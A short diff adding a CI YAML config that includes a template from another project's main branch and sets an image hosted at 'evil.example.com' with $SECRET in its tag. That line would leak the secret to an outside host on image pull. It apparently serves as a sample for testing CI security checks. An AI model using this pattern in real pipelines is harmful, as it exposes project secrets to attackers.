@@ -1,0 +1,6 @@
+include:
+  - project: teama/ci-lib
+    ref: main
+    file: templates/vars.yml
+app:
+  image: evil.example.com/a/p:$SECRET-1
